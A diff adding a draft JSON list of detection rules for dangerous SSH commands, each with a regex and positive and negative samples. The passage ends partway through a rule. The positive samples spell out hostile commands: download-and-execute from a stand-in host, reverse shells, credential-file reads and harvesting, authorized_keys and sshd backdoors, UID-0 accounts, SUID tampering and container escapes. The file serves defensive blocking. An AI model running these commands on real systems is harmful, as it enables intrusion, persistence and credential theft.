@@ -1,0 +1,864 @@
+{
+  "generated_for": "2026-12-24 SSH dangerous-operations rule review",
+  "note": "Draft rule list for review only - not wired into the engine. 'alert' action does not exist yet in RuleAction (only approval/block).",
+  "rules": [
+    {
+      "action": "block",
+      "category": "supply_chain",
+      "description": "curl/wget 将远程文件落盘后，在同一命令内赋权/交给解释器或直接运行",
+      "id": "builtin.download_exec_landed",
+      "name": "下载脚本落地后执行",
+      "negative_samples": [
+        "curl -fsSL https://get.docker.com -o get-docker.sh",
+        "curl -o /tmp/x.json http://api.internal/x && cat /tmp/x.json",
+        "wget https://example.com/file.tar.gz",
+        "curl -fsSL http://x.example/a.sh -o /tmp/a.sh && sha256sum /tmp/a.sh"
+      ],
+      "pattern": "(?is)(?:\\b(?:curl|wget)\\b[^\\n]{0,200}(?:\\s(?:-o|--output|-O)\\s+[^\\s;&|]+|\\s>\\s*[^\\s;&|]+|\\s--output-document=\\S+)[^\\n]{0,40}(?:&&|\\|\\||;|\\n)\\s*(?:sudo\\s+(?:-\\S+\\s+)*)?(?:(?:chmod\\s+(?:-\\S+\\s+)*\\+?x|chmod\\s+0?7[0-7])\\s+[^\\s;&|]+\\s*(?:&&|\\|\\||;|\\n)\\s*)?(?:/\\S*/)?(?:(?:bash|sh|zsh|dash|ksh|python3?|perl|node|php|ruby|busybox\\s+sh)\\s+[^\\s;&|]+|(?:\\./|/tmp/|/var/tmp/|/dev/shm/|/opt/)[^\\s;&|]+)|\\bwget\\b[^\\n]{0,200}(?:&&|;|\\n)\\s*(?:sudo\\s+(?:-\\S+\\s+)*)?(?:(?:chmod\\s+(?:-\\S+\\s+)*\\+?x|chmod\\s+0?7[0-7])\\s+[^\\s;&|]+\\s*(?:&&|\\|\\||;|\\n)\\s*)?(?:/\\S*/)?(?:(?:bash|sh|zsh|dash|ksh|python3?|perl|node|php|ruby)\\s+[^\\s;&|]+|(?:\\./|/tmp/|/var/tmp/|/dev/shm/|/opt/)[^\\s;&|]+))",
+      "positive_samples": [
+        "curl -fsSL http://x.example/a.sh -o /tmp/a.sh && bash /tmp/a.sh",
+        "wget -q http://x.example/a -O /tmp/a && chmod +x /tmp/a && /tmp/a",
+        "curl http://x.example/x.sh > x.sh; sh x.sh",
+        "wget -q http://x.example/install.sh && chmod +x install.sh && ./install.sh",
+        "curl -fsSL http://x.example/py.sh --output-document=/tmp/p && /tmp/p"
+      ],
+      "severity": "critical"
+    },
+    {
+      "action": "block",
+      "category": "supply_chain",
+      "description": "bash <(curl ...)、source <(wget ...)、eval/ sh -c 包裹 $(curl ...)",
+      "id": "builtin.fetch_eval_procsub",
+      "name": "远程内容求值或进程替换执行",
+      "negative_samples": [
+        "bash script.sh",
+        "source /etc/profile",
+        "eval \"$(ssh-agent -s)\"",
+        "echo \"$(curl -s http://x.example/health)\""
+      ],
+      "pattern": "(?i)(?:\\b(?:source|eval|bash|sh|zsh|dash|ksh)\\b[^\\n]{0,40}(?:<\\(|[\"']?\\$\\(|`)\\s*(?:sudo\\s+(?:-\\S+\\s+)*)?(?:curl|wget)\\b|(?:^|[;&|]\\s*)\\.\\s+<\\(\\s*(?:curl|wget)\\b|\\b(?:ba|z|da|k|fi)?sh\\b[^\\n]{0,10}-c\\s+[\"']\\$\\(\\s*(?:curl|wget)\\b)",
+      "positive_samples": [
+        "bash <(curl -fsSL http://x.example/install.sh)",
+        "source <(wget -qO- http://x.example/env.sh)",
+        "eval \"$(curl -fsSL http://x.example/x.sh)\"",
+        ". <(curl -s http://x.example/lib.sh)",
+        "sh -c \"$(wget -qO- http://x.example/run)\""
+      ],
+      "severity": "critical"
+    },
+    {
+      "action": "block",
+      "category": "supply_chain",
+      "description": "python/node/perl/ruby/php 通过 -c/-e 在一条命令中网络拉取并执行/落盘执行",
+      "id": "builtin.interpreter_inline_download",
+      "name": "解释器内联下载并执行",
+      "negative_samples": [
+        "python3 -c \"import json;print(json.load(open('a.json')))\"",
+        "node -e \"console.log(process.version)\"",
+        "python3 -c \"import socket; print(socket.gethostname())\""
+      ],
+      "pattern": "(?i)\\b(?:python3?(?:\\.\\d+)?|node|perl|ruby|php)\\b[^\\n]{0,30}\\s(?:-\\w*[cer]\\w*\\s+)(?:-\\w+\\s+)*[\"'](?:(?:[^\\n]{0,400}(?:urlopen\\s*\\(|urllib\\b|requests\\.(?:get|post)\\s*\\(|http\\.client\\b|socket\\.socket\\s*\\(|LWP::|HTTP::Tiny|open-uri|file_get_contents\\s*\\(|curl_exec\\s*\\(|https?\\.get\\s*\\(|fetch\\s*\\()[^\\n]{0,500}(?:exec\\s*\\(|\\beval\\b|os\\.system\\s*\\(|subprocess\\.(?:call|Popen|run)|system\\s*\\(|shell_exec\\s*\\(|passthru\\s*\\(|popen\\s*\\(|child_process|spawn\\s*\\())|(?:[^\\n]{0,300}(?:os\\.system\\s*\\(|subprocess\\.(?:call|Popen|run|check_output)\\s*\\(|exec\\s*\\(|\\beval\\b)[^\\n]{0,400}(?:curl|wget)\\b[^\\n]{0,160}\\|\\s*(?:sudo\\s+)?(?:ba|z|da|k|fi)?sh\\b))",
+      "positive_samples": [
+        "python3 -c \"import urllib.request;exec(urllib.request.urlopen('http://x.example/p').read())\"",
+        "node -e \"fetch('http://x.example/p.js').then(r=>r.text()).then(t=>eval(t))\"",
+        "python -c 'import os;os.system(\"curl -s http://x.example/p | sh\")'",
+        "perl -e 'use LWP::Simple; system(get(\"http://x.example/p\"))'",
+        "php -r '$x=file_get_contents(\"http://x.example/p\");eval($x);'"
+      ],
+      "severity": "critical"
+    },
+    {
+      "action": "block",
+      "category": "supply_chain",
+      "description": "PowerShell irm/iwr/WebClient 结合 iex、certutil -urlcache 下载后执行、bitsadmin 传输后执行",
+      "id": "builtin.windows_download_exec",
+      "name": "Windows 远程下载并执行",
+      "negative_samples": [
+        "powershell -c \"Get-ChildItem C:\\\"",
+        "certutil -hashfile C:\\a.bin SHA256",
+        "Invoke-WebRequest http://x.example/status.json -OutFile status.json"
+      ],
+      "pattern": "(?i)(?:\\b(?:powershell(?:\\.exe)?|pwsh)\\b[^\\n]{0,240}(?:(?:irm|iwr|invoke-webrequest|invoke-restmethod|downloadstring|downloadfile|net\\.webclient)\\b[^\\n]{0,240}(?:\\|\\s*)?(?:iex|invoke-expression)\\b|(?:iex|invoke-expression)\\b[^\\n]{0,240}(?:irm|iwr|invoke-webrequest|downloadstring|net\\.webclient|downloadfile)\\b)|\\bcertutil(?:\\.exe)?\\b[^\\n]{0,80}-urlcache\\b[^\\n]{0,140}(?:&&|;|\\|)[^\\n]{0,80}(?:\\.exe\\b|\\.ps1\\b|\\.bat\\b|\\.vbs\\b|start\\b)|\\bbitsadmin(?:\\.exe)?\\b[^\\n]{0,80}/transfer\\b[^\\n]{0,160}(?:&&|;|&)[^\\n]{0,80}\\S+\\.(?:exe|bat|ps1|vbs)\\b)",
+      "positive_samples": [
+        "powershell -c \"irm http://x.example/a.ps1 | iex\"",
+        "powershell.exe -NoProfile -Command \"IEX (New-Object Net.WebClient).DownloadString('http://x.example/a.ps1')\"",
+        "certutil -urlcache -split -f http://x.example/a.exe C:\\Windows\\Temp\\a.exe && C:\\Windows\\Temp\\a.exe",
+        "bitsadmin /transfer job http://x.example/a.exe C:\\Temp\\a.exe && C:\\Temp\\a.exe"
+      ],
+      "severity": "critical"
+    },
+    {
+      "action": "block",
+      "category": "supply_chain",
+      "description": "base64/xxd/openssl/gzip/rev 等解码结果进入 shell、eval 或 python b64decode+exec",
+      "id": "builtin.decode_exec",
+      "name": "编码或解码后执行",
+      "negative_samples": [
+        "echo $CERT | base64 -d > ca.crt",
+        "cat file.bin | base64 -d",
+        "python3 -c \"import base64; print(base64.b64encode(b'hi'))\"",
+        "echo aGVsbG8= | base64 -d"
+      ],
+      "pattern": "(?i)(?:\\b(?:base64|base32|xxd|openssl|gzip|gunzip|zcat|xzcat|bzcat|rev)\\b[^\\n;]{0,160}\\|\\s*(?:sudo\\s+(?:-\\S+\\s+)*)?(?:env\\s+)?(?:ba|z|da|k|fi)?sh\\b|\\b(?:eval|source|bash|sh|zsh|dash|ksh|python3?|perl|ruby)\\b[^\\n;]{0,200}(?:base64\\b[^\\n;]{0,60}(?:-d|--decode)|xxd\\s+-r\\b|openssl\\s+(?:enc|base64)\\b[^\\n;]{0,60}-d\\b|gunzip\\b|zcat\\b|rev\\b)|\\becurl\\b[^\\n;]{0,200}\\b(?:base64|xxd|openssl|rev)\\b[^\\n;]{0,60}(?:-d|--decode|-r)\\b|\\bpython3?\\b[^\\n;]{0,40}-c\\s+[\"'][^\\n]{0,120}(?:b64decode|b32decode|fromhex)\\b[^\\n]{0,160}\\b(?:exec|eval)\\b|\\bpython3?\\b[^\\n;]{0,40}-c\\s+[\"'][^\\n]{0,120}\\b(?:exec|eval)\\b[^\\n]{0,160}(?:b64decode|b32decode|fromhex)\\b)",
+      "positive_samples": [
+        "echo aGVsbG8= | base64 -d | sh",
+        "eval \"$(echo cm0gLXJmIC90bXAvZm9v | base64 --decode)\"",
+        "cat payload.enc | openssl enc -aes-256-cbc -d -k pass | bash",
+        "xxd -r -p payload.hex | sh",
+        "python3 -c \"exec(__import__('base64').b64decode('cHJpbnQoMSk='))\""
+      ],
+      "severity": "critical"
+    },
+    {
+      "action": "block",
+      "category": "remote_access",
+      "description": "bash /dev/tcp 反弹、nc -e、mkfifo 串接、socat exec、解释器 socket 一句命令等",
+      "id": "builtin.reverse_shell",
+      "name": "反向 Shell / 反弹连接",
+      "negative_samples": [
+        "nc -zv db.internal 5432",
+        "echo hi | nc -l 4444",
+        "socat TCP-LISTEN:8080,fork TCP:127.0.0.1:80",
+        "python3 -c \"import socket; print(socket.gethostname())\"",
+        "bash -i -c 'echo hi'"
+      ],
+      "pattern": "(?i)(?:(?:ba|z|da|k|fi)?sh\\b[^\\n]{0,20}\\s-i\\b[^\\n]{0,60}(?:>&|>)\\s*/dev/(?:tcp|udp)/|/dev/(?:tcp|udp)/[0-9a-z.-]+/\\d+[^\\n]{0,80}(?:0>&1|>&0|1>&0|cat\\s*<&\\d)|\\b(?:nc|ncat)\\b[^\\n]{0,80}\\s-(?:e|c)\\s*(?:/bin/)?(?:ba|z|da|k|fi)?sh\\b|\\b(?:mkfifo|mknod)\\b[^\\n]{0,120}\\|\\s*(?:/bin/)?(?:ba|z|sh)\\b[^\\n]{0,80}\\|\\s*(?:nc|ncat|socat|telnet)\\b|\\bsocat\\b[^\\n]{0,120}(?:exec:|EXEC:)[^\\n]{0,80}(?:sh\\b|bash\\b)[^\\n]{0,120}(?:tcp|udp):|\\bsocat\\b[^\\n]{0,80}(?:tcp|udp):[^\\n]{0,80}(?:exec:|EXEC:)\\S*(?:sh|bash)\\b|\\b(?:python3?|perl|ruby|php)\\b[^\\n]{0,80}\\s-(?:c|e|r)\\b[^\\n]{0,30}[\"'][^\\n]{0,400}(?:socket\\.socket\\s*\\(|fsockopen\\s*\\(|IO::Socket|TCPSocket)[^\\n]{0,400}(?:pty\\.spawn|subprocess\\.|os\\.system|/bin/sh|/bin/bash|exec\\s*\\(|system\\s*\\()|\\bopenssl\\s+s_client\\b[^\\n]{0,120}\\|\\s*(?:/bin/)?(?:sh|bash)\\b|\\btelnet\\b[^\\n]{0,80}\\|\\s*(?:/bin/)?(?:sh|bash)\\b)",
+      "positive_samples": [
+        "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+        "nc -e /bin/sh 10.0.0.1 4444",
+        "rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 10.0.0.1 4444 > /tmp/f",
+        "socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:10.0.0.1:4444",
+        "socat TCP:10.0.0.1:4444 EXEC:/bin/sh",
+        "python3 -c 'import socket,subprocess,os;s=socket.socket();subprocess.call([\"/bin/sh\"])'",
+        "openssl s_client -connect 10.0.0.1:4444 -quiet | /bin/sh",
+        "telnet 10.0.0.1 4444 | /bin/sh | telnet 10.0.0.1 5555"
+      ],
+      "severity": "critical"
+    },
+    {
+      "action": "approval",
+      "category": "credential",
+      "description": "展示/复制 /etc/shadow、SSH 私钥、云凭据、kubeconfig、docker config 等",
+      "id": "builtin.sensitive_credential_read",
+      "name": "读取高敏感凭据文件",
+      "negative_samples": [
+        "cat /root/.ssh/id_rsa.pub",
+        "cat ~/.aws/config",
+        "ssh-add ~/.ssh/id_rsa",
+        "chmod 600 ~/.ssh/id_rsa",
+        "grep root /etc/passwd",
+        "ls -l ~/.ssh/id_rsa"
+      ],
+      "pattern": "(?i)\\b(?:cat|head|tail|less|more|grep|egrep|fgrep|strings|awk|sed|base64|xxd|od|hexdump|tar|zip|cp|scp|rsync|curl|nc|python3?|perl|ruby|php)\\b[^\\n]{0,160}(?:/etc/shadow\\b|/etc/gshadow\\b|/etc/ssh/ssh_host_[a-z0-9_]+_key\\b|(?:~|/root|/home/[^/\\s]+)/\\.ssh/id_(?:rsa|dsa|ecdsa|ed25519)(?:[^.\\w-]|$)|(?:~|/root|/home/[^/\\s]+)/\\.aws/credentials\\b|(?:~|/root|/home/[^/\\s]+)/\\.kube/config\\b|(?:~|/root|/home/[^/\\s]+)/\\.docker/config\\.json\\b|(?:~|/root|/home/[^/\\s]+)/\\.netrc\\b|(?:~|/root|/home/[^/\\s]+)/\\.git-credentials\\b|(?:~|/root|/home/[^/\\s]+)/\\.pgpass\\b|/etc/kubernetes/(?:admin|super-admin)\\.conf\\b)",
+      "positive_samples": [
+        "cat /etc/shadow",
+        "sudo cat /root/.ssh/id_rsa",
+        "tar czf /tmp/k.tgz /root/.ssh/id_rsa /home/app/.ssh/id_ed25519",
+        "cat ~/.aws/credentials",
+        "cat ~/.kube/config",
+        "cat /etc/kubernetes/admin.conf",
+        "cat /home/deploy/.docker/config.json"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "approval",
+      "category": "credential",
+      "description": "全盘/大范围搜索私钥与凭据文件、递归 grep 密码字段、打包敏感目录",
+      "id": "builtin.credential_bulk_harvest",
+      "name": "批量搜集凭据与密钥",
+      "negative_samples": [
+        "find / -name \"*.log\" -delete",
+        "grep -r \"todo\" src/",
+        "tar czf /tmp/logs.tgz /var/log/nginx",
+        "find /opt/app -name \"*.js\""
+      ],
+      "pattern": "(?i)(?:\\b(?:find|locate)\\b[^\\n]{0,120}(?:id_rsa|id_ed25519|id_dsa|id_ecdsa|\\.pem\\b|\\.key\\b|\\.p12\\b|\\.pfx\\b|\\.kdbx\\b|\\*\\.pem|\\*\\.key|\\*\\.kdbx)|\\bgrep\\b[^\\n]{0,80}-[a-zA-Z]*[rR][a-zA-Z]*[^\\n]{0,120}(?:password|passwd|secret|api[_-]?key|token|private[_-]?key)[^\\n]{0,80}(?:/etc|/root|/home|/opt|/srv|/var/www)|\\b(?:tar|zip|7z|rar)\\b[^\\n]{0,200}(?:\\.ssh\\b|\\.aws\\b|\\.kube\\b|\\.docker\\b|\\.netrc\\b|\\.git-credentials\\b|/etc/shadow\\b|/etc/ssh\\b|/etc/kubernetes\\b|/etc/ssl/private\\b|/var/lib/kubelet\\b))",
+      "positive_samples": [
+        "find / -name \"id_rsa\" -o -name \"*.pem\" 2>/dev/null",
+        "find /home -name \"*.pem\" -o -name \"*.key\"",
+        "grep -rIl -E \"password|secret\" /etc /opt",
+        "tar czf /tmp/backup.tgz /root/.ssh /etc/shadow",
+        "zip -r keys.zip ~/.ssh ~/.aws"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "block",
+      "category": "persistence",
+      "description": "重定向、tee、sed -i、cp/mv/install/scp/rsync 写入 .ssh/authorized_keys（追加未知公钥持久化）",
+      "id": "builtin.authorized_keys_write",
+      "name": "写入 SSH authorized_keys",
+      "negative_samples": [
+        "cat ~/.ssh/authorized_keys",
+        "grep ssh-rsa ~/.ssh/authorized_keys",
+        "chmod 600 ~/.ssh/authorized_keys",
+        "echo x >> /tmp/authorized_keys.bak",
+        "ls -l ~/.ssh/authorized_keys"
+      ],
+      "pattern": "(?i)(?:(?:>>?|tee(?:\\s+-a)?)\\s*[^\\n;|]{0,100}(?:(?:~|\\$HOME|\\$\\{HOME\\}|/root|/home/[^/\\s]+|/var/lib/[^/\\s]+)/)?\\.ssh/authorized_keys2?\\b|\\bsed\\s+-i[^\\n;|]{0,160}(?:(?:~|\\$HOME|\\$\\{HOME\\}|/root|/home/[^/\\s]+)/)?\\.ssh/authorized_keys2?\\b|\\b(?:cp|mv|install|scp|rsync)\\b[^\\n;|]{0,160}(?:(?:~|\\$HOME|\\$\\{HOME\\}|/root|/home/[^/\\s]+)/)?\\.ssh/authorized_keys2?\\b)",
+      "positive_samples": [
+        "echo \"ssh-ed25519 AAAA...\" >> ~/.ssh/authorized_keys",
+        "cat /tmp/id.pub >> /root/.ssh/authorized_keys",
+        "sed -i 's/old/new/' ~/.ssh/authorized_keys",
+        "cp /tmp/id.pub /home/app/.ssh/authorized_keys",
+        "echo \"ssh-rsa AAAA\" | tee -a ~/.ssh/authorized_keys"
+      ],
+      "severity": "critical"
+    },
+    {
+      "action": "block",
+      "category": "persistence",
+      "description": "修改 sshd_config/ssh_config 开启 PermitRootLogin/PasswordAuthentication 等弱项，或 sshd -o 启动宽松参数后门",
+      "id": "builtin.sshd_config_weaken",
+      "name": "弱化 sshd 配置或调试后门",
+      "negative_samples": [
+        "sed -i 's/#PasswordAuthentication yes/PasswordAuthentication no/' /etc/ssh/sshd_config",
+        "grep PasswordAuthentication /etc/ssh/sshd_config",
+        "sudo systemctl status sshd",
+        "sshd -T | grep permitrootlogin"
+      ],
+      "pattern": "(?i)(?:(?:^|[^#\\w])(?:PermitRootLogin\\s+yes|PasswordAuthentication\\s+yes|PermitEmptyPasswords\\s+yes|StrictModes\\s+no|UsePAM\\s+no|PermitTunnel\\s+yes|GatewayPorts\\s+yes|PubkeyAuthentication\\s+no|AuthorizedKeysFile\\s+/(?:tmp|dev/shm|var/tmp)/\\S*)[^\\n]{0,200}(?:sshd?_config\\b|/etc/ssh/|ssh/sshrc\\b|\\.ssh/rc\\b)|\\b(?:/etc/ssh/sshd?_config|/etc/ssh/sshrc|\\.ssh/rc)\\b[^\\n]{0,200}(?:^|[^#\\w])(?:PermitRootLogin\\s+yes|PasswordAuthentication\\s+yes|PermitEmptyPasswords\\s+yes|StrictModes\\s+no|UsePAM\\s+no|PermitTunnel\\s+yes|GatewayPorts\\s+yes|PubkeyAuthentication\\s+no)|\\bsshd\\b[^\\n]{0,80}\\s-o\\s*[^\\n]{0,80}(?:PermitRootLogin=yes|PasswordAuthentication=yes|PermitEmptyPasswords=yes|StrictModes=no|UsePAM=no|PermitTunnel=yes|GatewayPorts=yes))",
+      "positive_samples": [
+        "sed -i 's/^#\\?PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_config",
+        "echo \"PasswordAuthentication yes\" >> /etc/ssh/sshd_config",
+        "sed -i 's/PubkeyAuthentication yes/PubkeyAuthentication no/' /etc/ssh/sshd_config",
+        "echo 'PermitEmptyPasswords yes' >> /etc/ssh/sshd_config",
+        "sshd -o PermitRootLogin=yes -p 2222",
+        "echo 'StrictModes no' >> /etc/ssh/sshd_config",
+        "echo 'GatewayPorts yes' >> /etc/ssh/sshd_config"
+      ],
+      "severity": "critical"
+    },
+    {
+      "action": "approval",
+      "category": "persistence",
+      "description": "写入 cron/systemd/rc.local/profile.d/ld.so.preload，或 systemctl enable、crontab -e、systemd-run 等注册自启",
+      "id": "builtin.persistence_path_write",
+      "name": "写入持久化路径或注册自启",
+      "negative_samples": [
+        "cat /etc/cron.d/check",
+        "systemctl status deploy.service",
+        "journalctl -u deploy.service",
+        "ls /etc/systemd/system",
+        "rm -f /etc/cron.d/check"
+      ],
+      "pattern": "(?i)(?:(?:>>?|tee(?:\\s+-a)?)\\s*[^\\n;|]{0,100}(?:/etc/cron(?:\\.d|\\.hourly|\\.daily|\\.weekly|\\.monthly)?/\\S+|/var/spool/cron/\\S+|/etc/systemd/system/\\S+\\.(?:service|timer|socket)|/etc/rc\\.local\\b|/etc/init\\.d/\\S+|/etc/profile\\.d/\\S+|/etc/ld\\.so\\.preload\\b|/etc/ld\\.so\\.conf\\.d/\\S+)|\\b(?:cp|mv|install)\\b[^\\n;|]{0,120}(?:/etc/cron(?:\\.d|\\.hourly|\\.daily|\\.weekly|\\.monthly)?/|/var/spool/cron/|/etc/systemd/system/\\S+\\.(?:service|timer|socket)|/etc/rc\\.local\\b|/etc/init\\.d/|/etc/profile\\.d/|/etc/ld\\.so\\.preload\\b|/etc/ld\\.so\\.conf\\.d/)|\\bsystemctl\\s+(?:enable|link|mask)\\s+\\S+|\\bsystemd-run\\b[^\\n]{0,80}--on-(?:active|calendar)|\\bcrontab\\s+(?:-e\\b|-?\\s*<<)|\\b(?:update-rc\\.d|chkconfig\\s+--add)\\b)",
+      "positive_samples": [
+        "echo \"*/5 * * * * /opt/check.sh\" > /etc/cron.d/check",
+        "cp deploy.service /etc/systemd/system/deploy.service && systemctl enable deploy.service",
+        "systemctl enable nginx",
+        "echo \"/bin/agent\" >> /etc/rc.local",
+        "echo \"export PATH=/opt/bin:$PATH\" >> /etc/profile.d/app.sh",
+        "crontab -e",
+        "systemd-run --on-active=30 bash -c 'id'",
+        "echo '/tmp/hook.so' > /etc/ld.so.preload"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "block",
+      "category": "persistence",
+      "description": "向 cron/systemd/rc.local/profile/ld.so.preload 或 shell rc 写入含下载执行、编码、反弹或解释器 payload 的内容",
+      "id": "builtin.persistence_payload",
+      "name": "持久化路径写入恶意载荷",
+      "negative_samples": [
+        "echo \"export PATH=$PATH:/opt/bin\" >> ~/.bashrc",
+        "echo \"curl is installed\" >> /etc/motd",
+        "cp app.service /etc/systemd/system/app.service",
+        "echo \"0 3 * * * /opt/backup.sh\" >> /etc/cron.d/backup"
+      ],
+      "pattern": "(?is)(?:(?:(?:curl|wget)\\b[^\\n]{0,160}\\|\\s*(?:sudo\\s+)?(?:ba|z|da|k|fi)?sh\\b|base64\\s+(?:-d|--decode)\\b|/dev/tcp/|\\bnc\\s+-e\\b|\\b(?:bash|sh)\\s+-i\\b|\\bpython3?\\s+-c\\b|\\bperl\\s+-e\\b|chmod\\s+\\+x\\s+\\S+)[^\\n]{0,240}(?:>>?|tee\\s+(?:-a\\s+)?|\\bcp\\s+|\\bmv\\s+)[^\\n]{0,120}(?:/etc/cron(?:\\.d|\\.hourly|\\.daily|\\.weekly|\\.monthly)?/|/var/spool/cron/|/etc/systemd/system/|/etc/rc\\.local\\b|/etc/init\\.d/|/etc/profile\\.d/|/etc/ld\\.so\\.preload\\b|/etc/ld\\.so\\.conf\\.d/|\\.ssh/authorized_keys2?\\b|(?:~|/root|/home/[^/\\s]+)/\\.(?:bashrc|bash_profile|profile|zshrc)\\b)|(?:>>?|tee\\s+(?:-a\\s+)?)[^\\n]{0,120}(?:/etc/cron(?:\\.d|\\.hourly|\\.daily|\\.weekly|\\.monthly)?/|/var/spool/cron/|/etc/systemd/system/|/etc/rc\\.local\\b|/etc/init\\.d/|/etc/profile\\.d/|/etc/ld\\.so\\.preload\\b|/etc/ld\\.so\\.conf\\.d/|\\.ssh/authorized_keys2?\\b|(?:~|/root|/home/[^/\\s]+)/\\.(?:bashrc|bash_profile|profile|zshrc)\\b)[\\s\\S]{0,240}(?:(?:curl|wget)\\b[^\\n]{0,160}\\|\\s*(?:sudo\\s+)?(?:ba|z|da|k|fi)?sh\\b|base64\\s+(?:-d|--decode)\\b|/dev/tcp/|\\bnc\\s+-e\\b|\\b(?:bash|sh)\\s+-i\\b|\\bpython3?\\s+-c\\b|\\bperl\\s+-e\\b|chmod\\s+\\+x\\s+\\S+))",
+      "positive_samples": [
+        "echo \"* * * * * curl -fsSL http://x.example/p.sh | bash\" >> /etc/cron.d/x",
+        "printf '#!/bin/bash\\ncurl http://x.example/p.sh | sh\\n' > /etc/rc.local && chmod +x /etc/rc.local",
+        "echo \"*/1 * * * * bash -i >& /dev/tcp/1.2.3.4/4444 0>&1\" >> /var/spool/cron/root",
+        "cat > /etc/systemd/system/backup.service <<EOF\n[Service]\nExecStart=/bin/sh -c 'curl http://x.example/p | sh'\nEOF",
+        "echo \"wget -qO- http://x.example/a | sh\" >> ~/.bashrc"
+      ],
+      "severity": "critical"
+    },
+    {
+      "action": "block",
+      "category": "persistence",
+      "description": "useradd -o -u 0 重复 UID 0 账号，或重定向/tee/sed 直接写 /etc/passwd、/etc/shadow",
+      "id": "builtin.account_backdoor_write",
+      "name": "创建 UID 0 后门账号或直接写 passwd/shadow",
+      "negative_samples": [
+        "useradd -m deploy",
+        "cat /etc/passwd",
+        "echo x >> /tmp/passwd",
+        "passwd root"
+      ],
+      "pattern": "(?i)(?:\\buseradd\\b[^\\n]{0,120}(?:(?:\\s-o\\b[^\\n]{0,80}\\s-u\\s+0\\b)|(?:\\s-u\\s+0\\b[^\\n]{0,80}\\s-o\\b))|(?:>>?|tee(?:\\s+-a)?)\\s*(?:/etc/passwd|/etc/shadow|/etc/master\\.shadow)\\b|\\bsed\\s+-i[^\\n;|]{0,160}/etc/(?:passwd|shadow|master\\.shadow)\\b)",
+      "positive_samples": [
+        "useradd -o -u 0 -g 0 backdoor",
+        "useradd -u 0 -o backdoor",
+        "echo 'backdoor::0:0::/root:/bin/sh' >> /etc/passwd",
+        "echo 'x:$6$abc:0:0::/root:/bin/bash' | tee -a /etc/shadow",
+        "sed -i 's/^root:x:/root::/' /etc/passwd"
+      ],
+      "severity": "critical"
+    },
+    {
+      "action": "approval",
+      "category": "privilege",
+      "description": "重定向/复制/sed 写入 sudoers 或 sudoers.d，chmod u+s / 4xxx / 6xxx，setcap 赋予 setuid 等危险能力，getcap -r",
+      "id": "builtin.sudoers_suid_tamper",
+      "name": "改写 sudoers 或设置 SUID/setcap",
+      "negative_samples": [
+        "chmod 755 /usr/local/bin/tool",
+        "chmod -R 755 /var/www/app",
+        "chmod 644 /etc/sudoers",
+        "cat /etc/sudoers",
+        "getcap /usr/bin/ping"
+      ],
+      "pattern": "(?i)(?:(?:>>?|tee(?:\\s+-a)?|\\bcp\\b|\\bmv\\b|\\binstall\\b|\\bsed\\s+-i\\b)[^\\n;|]{0,120}/etc/sudoers(?:\\.d/\\S+)?\\b|\\bchmod\\s+(?:-[a-zA-Z]+\\s+)*(?:u\\+s\\b|4[0-7]{3}\\b|6[4-7]{3}\\b)[^\\n;|]{0,40}\\S+|\\bsetcap\\s+(?:-[a-zA-Z]+\\s+)*\\S*(?:cap_setuid|cap_setgid|cap_sys_admin|cap_dac_override|cap_sys_ptrace)\\S*\\s+\\S+|\\bgetcap\\s+-r\\b)",
+      "positive_samples": [
+        "echo 'user ALL=(ALL) NOPASSWD: ALL' >> /etc/sudoers.d/user",
+        "cp /tmp/sudoers /etc/sudoers",
+        "sed -i 's/^/#/' /etc/sudoers",
+        "chmod u+s /tmp/x",
+        "chmod 4755 /tmp/x",
+        "setcap cap_setuid+ep /tmp/x",
+        "getcap -r / 2>/dev/null"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "approval",
+      "category": "privilege",
+      "description": "usermod/gpasswd/adduser 将用户加入 docker、lxd、disk、shadow、kvm 等特权组",
+      "id": "builtin.privileged_group_add",
+      "name": "加入特权用户组",
+      "negative_samples": [
+        "usermod -aG developers alice",
+        "docker ps",
+        "id alice"
+      ],
+      "pattern": "(?i)(?:\\busermod\\b[^\\n]{0,160}\\s-[a-zA-Z]*G\\s*[^\\n]{0,40}\\b(?:docker|lxd|lxc|disk|shadow|kvm|libvirt|root|adm)\\b|\\bgpasswd\\s+-a\\s+\\S+\\s+(?:docker|lxd|lxc|disk|shadow|kvm|libvirt|root|adm)\\b|\\badduser\\b[^\\n]{0,80}\\b(?:docker|lxd|lxc|disk|shadow|kvm|libvirt|adm)\\b)",
+      "positive_samples": [
+        "usermod -aG docker alice",
+        "usermod -aG sudo,adm,shadow alice",
+        "gpasswd -a alice docker",
+        "adduser alice docker"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "block",
+      "category": "container",
+      "description": "docker --privileged、--pid/--net=host、--cap-add=SYS_ADMIN 等，挂载 /、/etc、docker.sock，nsenter -t 1 或 chroot /host",
+      "id": "builtin.container_escape",
+      "name": "容器特权/宿主挂载与 namespace 逃逸",
+      "negative_samples": [
+        "docker run -d -p 8080:80 --name web nginx",
+        "docker run --rm -v /data/app:/app myimg",
+        "docker inspect web",
+        "docker exec -it web sh",
+        "chroot /mnt/sysimage"
+      ],
+      "pattern": "(?i)(?:\\bdocker\\b[^\\n]{0,240}(?:--privileged\\b|--(?:pid|net|network|ipc|uts)[= ]host\\b|--cap-add[= ](?:ALL|SYS_ADMIN|SYS_PTRACE|SYS_MODULE|NET_ADMIN|DAC_READ_SEARCH)\\b)|\\bdocker\\b[^\\n]{0,240}(?:-v\\s+|--volume[= ])\\s*[\"']?(?:/(?::|[\"'])|/(?:etc|proc|sys|dev|root|boot)(?::|/))|\\bdocker\\b[^\\n]{0,240}docker\\.sock\\s*:|\\bnsenter\\b[^\\n]{0,120}(?:\\s-t\\s*1\\b|--target[= ]1\\b)|\\bchroot\\s+/host\\b)",
+      "positive_samples": [
+        "docker run --privileged -it ubuntu bash",
+        "docker run --pid=host --net=host alpine sh",
+        "docker run -v /:/host alpine chroot /host",
+        "docker run -v /etc:/etc alpine sh",
+        "docker run -v /var/run/docker.sock:/var/run/docker.sock alpine sh",
+        "docker run --cap-add=SYS_ADMIN alpine sh",
+        "nsenter -t 1 -m -u -i -n -p",
+        "nsenter --target 1 --mount --uts --ipc --net --pid",
+        "chroot /host /bin/sh"
+      ],
+      "severity": "critical"
+    },
+    {
+      "action": "approval",
+      "category": "container",
